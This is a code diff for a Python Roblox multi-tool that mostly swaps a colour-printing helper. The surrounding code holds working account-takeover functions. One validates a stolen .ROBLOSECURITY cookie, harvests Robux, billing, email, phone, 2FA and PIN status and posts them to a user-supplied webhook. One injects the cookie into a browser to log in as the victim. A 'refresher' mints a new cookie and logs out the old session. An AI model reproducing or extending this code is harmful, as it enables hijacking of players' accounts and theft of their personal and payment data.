@@ -12,30 +12,31 @@ import requests, json, time, os, re
 from typing import Literal, Optional
 from pathlib import Path
 
-from core.display import Colors, Colorate, get_inpt, Theme
+from core.display import Colors, get_inpt, Theme
+from core.terminal import horizontal
 
 def _hdr(): return {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36"}
 
 def roblox_user_info():
     cl = Theme.get_colors()
     un = get_inpt("roblox_username:")
-    print(Colorate.Horizontal(cl["head"], "  [+] Fetching data..."))
+    print(horizontal(cl["head"], "  [+] Fetching data..."))
     try:
         r = requests.post("https://users.roblox.com/v1/usernames/users", headers=_hdr(), json={"usernames": [un], "excludeBannedUsers": False})
         d = r.json()
         if not d['data']:
-            print(Colorate.Horizontal(cl["num"], "  [!] User not found."))
+            print(horizontal(cl["num"], "  [!] User not found."))
             return
         res = requests.get(f"https://users.roblox.com/v1/users/{d['data'][0]['id']}", headers=_hdr()).json()
         ln = "  " + "─" * 50
-        print(Colorate.Horizontal(cl["head"], ln))
+        print(horizontal(cl["head"], ln))
         inf = [("Username", res.get("name")), ("ID", res.get("id")), ("Display", res.get("displayName")), ("Banned", res.get("isBanned")), ("Created", res.get("created")), ("Verified", res.get("hasVerifiedBadge"))]
         for k, v in inf:
-            print(Colorate.Horizontal(cl["num"], f"  [>] {k:<12}: ") + Colorate.Horizontal(cl["txt"], str(v)))
-        print(Colorate.Horizontal(cl["head"], ln))
+            print(horizontal(cl["num"], f"  [>] {k:<12}: ") + horizontal(cl["txt"], str(v)))
+        print(horizontal(cl["head"], ln))
     except Exception as e:
-        print(Colorate.Horizontal(cl["num"], f"  [!] Error: {e}"))
-    input(Colorate.Horizontal(cl["head"], "\n  Press Enter..."))
+        print(horizontal(cl["num"], f"  [!] Error: {e}"))
+    input(horizontal(cl["head"], "\n  Press Enter..."))
 
 def roblox_cookie_info():
     cl = Theme.get_colors()
@@ -44,11 +45,11 @@ def roblox_cookie_info():
     webhook_url = ""
     if send_hook == 'y':
         webhook_url = get_inpt("Webhook URL:").strip()
-    print(Colorate.Horizontal(cl["head"], "  [+] Validating cookie..."))
+    print(horizontal(cl["head"], "  [+] Validating cookie..."))
     try:
         r = requests.get("https://users.roblox.com/v1/users/authenticated", headers=_hdr(), cookies={".ROBLOSECURITY": ck})
         if r.status_code != 200:
-            print(Colorate.Horizontal(cl["num"], "  [!] Invalid Cookie (or IP locked)."))
+            print(horizontal(cl["num"], "  [!] Invalid Cookie (or IP locked)."))
             return
         
         j = r.json()
@@ -233,7 +234,7 @@ def roblox_cookie_info():
         except: pass
 
         ln = "  " + "─" * 60
-        print(Colorate.Horizontal(cl["head"], ln))
+        print(horizontal(cl["head"], ln))
         inf = [
             ("Username", username), 
             ("Display", display_name), 
@@ -265,11 +266,11 @@ def roblox_cookie_info():
             ("Avatar", avatar_url)
         ]
         for k, v in inf:
-            print(Colorate.Horizontal(cl["num"], f"  [>] {k:<12}: ") + Colorate.Horizontal(cl["txt"], str(v)))
-        print(Colorate.Horizontal(cl["head"], ln))
+            print(horizontal(cl["num"], f"  [>] {k:<12}: ") + horizontal(cl["txt"], str(v)))
+        print(horizontal(cl["head"], ln))
 
         if send_hook == 'y' and webhook_url:
-            print(Colorate.Horizontal(cl["head"], "  [+] Sending data to webhook..."))
+            print(horizontal(cl["head"], "  [+] Sending data to webhook..."))
             
             economy_str = f"**Robux:** {robux} R$\n**Pending:** {pending_rbx}\n**Billing (Credit):** {billing}\n**RAP:** {rap}\n**Transactions:** {transactions} R$ Spent\n**Premium:** {'✅ Yes' if premium else '❌ No'}\n**Cards Linked:** {cards}"
             security_str = f"**Email:** {email}\n**Phone:** {phone}\n**2FA:** {two_fa}\n**PIN:** {pin}"
@@ -303,14 +304,14 @@ def roblox_cookie_info():
             try:
                 hw_req = requests.post(webhook_url, json=payload)
                 if hw_req.status_code in [200, 204]:
-                    print(Colorate.Horizontal(cl["head"], "  [+] Sent to Webhook successfully!"))
+                    print(horizontal(cl["head"], "  [+] Sent to Webhook successfully!"))
                 else:
-                    print(Colorate.Horizontal(cl["num"], f"  [!] Webhook Error: {hw_req.status_code}"))
+                    print(horizontal(cl["num"], f"  [!] Webhook Error: {hw_req.status_code}"))
             except Exception as e:
-                print(Colorate.Horizontal(cl["num"], f"  [!] Webhook Post Error: {e}"))
+                print(horizontal(cl["num"], f"  [!] Webhook Post Error: {e}"))
     except Exception as e:
-        print(Colorate.Horizontal(cl["num"], f"  [!] Error: {e}"))
-    input(Colorate.Horizontal(cl["head"], "\n  Press Enter..."))
+        print(horizontal(cl["num"], f"  [!] Error: {e}"))
+    input(horizontal(cl["head"], "\n  Press Enter..."))
 
 def roblox_cookie_login():
     cl = Theme.get_colors()
@@ -320,80 +321,80 @@ def roblox_cookie_login():
         from selenium import webdriver
         dr = webdriver.Chrome()
         
-        print(Colorate.Horizontal(cl["head"], "  [+] Browser started. Injecting cookie..."))
+        print(horizontal(cl["head"], "  [+] Browser started. Injecting cookie..."))
         dr.get("https://www.roblox.com/Login")
         dr.add_cookie({"name": ".ROBLOSECURITY", "value": ck, "domain": ".roblox.com", "path": "/"})
         dr.refresh()
         dr.get("https://www.roblox.com/home")
-        print(Colorate.Horizontal(cl["head"], "  [+] Logged in! Keeping browser open..."))
-        input(Colorate.Horizontal(cl["head"], "  Press Enter to close browser and return."))
+        print(horizontal(cl["head"], "  [+] Logged in! Keeping browser open..."))
+        input(horizontal(cl["head"], "  Press Enter to close browser and return."))
         dr.quit()
     except Exception as e:
-        print(Colorate.Horizontal(cl["num"], f"  [!] Selenium error: {e}"))
+        print(horizontal(cl["num"], f"  [!] Selenium error: {e}"))
         input("\n  Press Enter...")
 
 def roblox_group_info():
     cl = Theme.get_colors()
     _id = get_inpt("group_id:")
-    print(Colorate.Horizontal(cl["head"], "  [+] Fetching group data..."))
+    print(horizontal(cl["head"], "  [+] Fetching group data..."))
     try:
         r = requests.get(f"https://groups.roblox.com/v1/groups/{_id}", headers=_hdr()).json()
         if "id" not in r:
-            print(Colorate.Horizontal(cl["num"], "  [!] Group not found."))
+            print(horizontal(cl["num"], "  [!] Group not found."))
             return
         ln = "  " + "─" * 50
-        print(Colorate.Horizontal(cl["head"], ln))
+        print(horizontal(cl["head"], ln))
         inf = [("Name", r.get("name")), ("Owner", r.get("owner", {}).get("username")), ("Members", r.get("memberCount")), ("Public", r.get("publicEntryAllowed")), ("Locked", r.get("isLocked"))]
         for k, v in inf:
-            print(Colorate.Horizontal(cl["num"], f"  [>] {k:<12}: ") + Colorate.Horizontal(cl["txt"], str(v)))
-        print(Colorate.Horizontal(cl["head"], ln))
-    except Exception as e: print(Colorate.Horizontal(cl["num"], f"  [!] Error: {e}"))
-    input(Colorate.Horizontal(cl["head"], "\n  Press Enter..."))
+            print(horizontal(cl["num"], f"  [>] {k:<12}: ") + horizontal(cl["txt"], str(v)))
+        print(horizontal(cl["head"], ln))
+    except Exception as e: print(horizontal(cl["num"], f"  [!] Error: {e}"))
+    input(horizontal(cl["head"], "\n  Press Enter..."))
 
 def roblox_asset_dl():
     cl = Theme.get_colors()
     _id = get_inpt("asset_id:")
-    print(Colorate.Horizontal(cl["head"], "  [+] Downloading asset..."))
+    print(horizontal(cl["head"], "  [+] Downloading asset..."))
     try:
         r = requests.get(f"https://assetdelivery.roblox.com/v1/asset/?id={_id}", headers=_hdr())
         if r.status_code != 200:
-            print(Colorate.Horizontal(cl["num"], "  [!] Asset not found."))
+            print(horizontal(cl["num"], "  [!] Asset not found."))
             return
         if not os.path.exists("output"): os.makedirs("output")
         with open(f"output/asset_{_id}.rbxm", "wb") as f: f.write(r.content)
-        print(Colorate.Horizontal(cl["head"], f"  [+] Saved to: output/asset_{_id}.rbxm"))
-    except Exception as e: print(Colorate.Horizontal(cl["num"], f"  [!] Error: {e}"))
-    input(Colorate.Horizontal(cl["head"], "\n  Press Enter..."))
+        print(horizontal(cl["head"], f"  [+] Saved to: output/asset_{_id}.rbxm"))
+    except Exception as e: print(horizontal(cl["num"], f"  [!] Error: {e}"))
+    input(horizontal(cl["head"], "\n  Press Enter..."))
 
 def roblox_name_history():
     cl = Theme.get_colors()
     un = get_inpt("roblox_username:")
-    print(Colorate.Horizontal(cl["head"], "  [+] Fetching name history..."))
+    print(horizontal(cl["head"], "  [+] Fetching name history..."))
     try:
         r = requests.post("https://users.roblox.com/v1/usernames/users", headers=_hdr(), json={"usernames": [un], "excludeBannedUsers": False})
         d = r.json()
         if not d.get('data'):
-            print(Colorate.Horizontal(cl["num"], "  [!] User not found."))
+            print(horizontal(cl["num"], "  [!] User not found."))
             return
         uid = d['data'][0]['id']
         res = requests.get(f"https://users.roblox.com/v1/users/{uid}/username-history?limit=50&sortOrder=Desc", headers=_hdr())
         
         ln = "  " + "─" * 50
-        print(Colorate.Horizontal(cl["head"], ln))
+        print(horizontal(cl["head"], ln))
         
         if res.status_code == 200:
             hist = res.json().get("data", [])
             if not hist:
-                print(Colorate.Horizontal(cl["num"], "  [>] No past usernames found."))
+                print(horizontal(cl["num"], "  [>] No past usernames found."))
             else:
                 for idx, entry in enumerate(hist):
-                    print(Colorate.Horizontal(cl["num"], f"  [{idx+1}] ") + Colorate.Horizontal(cl["txt"], entry.get("name")))
+                    print(horizontal(cl["num"], f"  [{idx+1}] ") + horizontal(cl["txt"], entry.get("name")))
         else:
-            print(Colorate.Horizontal(cl["num"], "  [!] API Error or Private History."))
+            print(horizontal(cl["num"], "  [!] API Error or Private History."))
             
-        print(Colorate.Horizontal(cl["head"], ln))
+        print(horizontal(cl["head"], ln))
     except Exception as e:
-        print(Colorate.Horizontal(cl["num"], f"  [!] Error: {e}"))
+        print(horizontal(cl["num"], f"  [!] Error: {e}"))
 class RobloxException(Exception): pass
 class InvalidCookie(RobloxException):
     def __init__(self, message='Invalid cookie'):
@@ -543,7 +544,7 @@ async def cookieRefresherSingleMode(string: str):
 def roblox_cookie_refresher():
     cl = Theme.get_colors()
     ck_raw = get_inpt("roblox_cookie (or paste hash):").strip()
-    print(Colorate.Horizontal(cl["head"], "  [+] Refreshing cookie..."))
+    print(horizontal(cl["head"], "  [+] Refreshing cookie..."))
     
     match = re.search(COOKIE_PATTERN, ck_raw)
     if match:
@@ -552,16 +553,16 @@ def roblox_cookie_refresher():
         if len(ck_raw) >= 100:
             ck = COOKIE_START + ck_raw
         else:
-            print(Colorate.Horizontal(cl["num"], "  [!] Invalid cookie format."))
-            input(Colorate.Horizontal(cl["head"], "\n  Press Enter..."))
+            print(horizontal(cl["num"], "  [!] Invalid cookie format."))
+            input(horizontal(cl["head"], "\n  Press Enter..."))
             return
 
     try:
         r1 = requests.post('https://auth.roblox.com/v2/logout', cookies={'.ROBLOSECURITY': ck}, headers=_hdr())
         csrf_token = r1.headers.get('x-csrf-token')
         if not csrf_token:
-            print(Colorate.Horizontal(cl["num"], "  [!] Could not fetch X-CSRF-Token. Cookie might be invalid/expired."))
-            input(Colorate.Horizontal(cl["head"], "\n  Press Enter..."))
+            print(horizontal(cl["num"], "  [!] Could not fetch X-CSRF-Token. Cookie might be invalid/expired."))
+            input(horizontal(cl["head"], "\n  Press Enter..."))
             return
 
         headers_ticket = _hdr()
@@ -577,15 +578,15 @@ def roblox_cookie_refresher():
             if ticket:
                 break
             
-            print(Colorate.Horizontal(cl["num"], f"  [*] Attempt {i+1}: HTTP {r2.status_code} | Text: {r2.text}"))
+            print(horizontal(cl["num"], f"  [*] Attempt {i+1}: HTTP {r2.status_code} | Text: {r2.text}"))
             
             new_csrf = r2.headers.get('x-csrf-token')
             if new_csrf:
                 headers_ticket['X-CSRF-Token'] = new_csrf
         
         if not ticket:
-            print(Colorate.Horizontal(cl["num"], "  [!] Failed to get Authentication Ticket."))
-            input(Colorate.Horizontal(cl["head"], "\n  Press Enter..."))
+            print(horizontal(cl["num"], "  [!] Failed to get Authentication Ticket."))
+            input(horizontal(cl["head"], "\n  Press Enter..."))
             return
 
         headers_redeem = _hdr()
@@ -600,8 +601,8 @@ def roblox_cookie_refresher():
         set_cookie_header = r3.headers.get('Set-Cookie', '')
         new_match = re.search(COOKIE_PATTERN, set_cookie_header)
         if not new_match:
-            print(Colorate.Horizontal(cl["num"], "  [!] Failed to generate new cookie from response."))
-            input(Colorate.Horizontal(cl["head"], "\n  Press Enter..."))
+            print(horizontal(cl["num"], "  [!] Failed to generate new cookie from response."))
+            input(horizontal(cl["head"], "\n  Press Enter..."))
             return
             
         new_cookie = new_match.group(1)
@@ -613,18 +614,18 @@ def roblox_cookie_refresher():
         requests.post('https://auth.roblox.com/v2/logout', cookies={'.ROBLOSECURITY': ck}, headers=headers_logout)
 
         ln = "  " + "─" * 60
-        print(Colorate.Horizontal(cl["head"], ln))
-        print(Colorate.Horizontal(cl["head"], "  [+] NEW COOKIE:"))
-        print(Colorate.Horizontal(cl["txt"], f"  {new_cookie}"))
-        print(Colorate.Horizontal(cl["head"], ln))
+        print(horizontal(cl["head"], ln))
+        print(horizontal(cl["head"], "  [+] NEW COOKIE:"))
+        print(horizontal(cl["txt"], f"  {new_cookie}"))
+        print(horizontal(cl["head"], ln))
 
         if not os.path.exists("output"): os.makedirs("output")
         save_path = f"output/refreshed_cookie_{int(time.time())}.txt"
         with open(save_path, "w", encoding="utf-8") as f:
             f.write(new_cookie)
-        print(Colorate.Horizontal(cl["head"], f"  [+] Saved to {save_path}"))
+        print(horizontal(cl["head"], f"  [+] Saved to {save_path}"))
 
     except Exception as e:
-        print(Colorate.Horizontal(cl["num"], f"  [!] Error: {e}"))
+        print(horizontal(cl["num"], f"  [!] Error: {e}"))
         
-    input(Colorate.Horizontal(cl["head"], "\n  Press Enter..."))
+    input(horizontal(cl["head"], "\n  Press Enter..."))
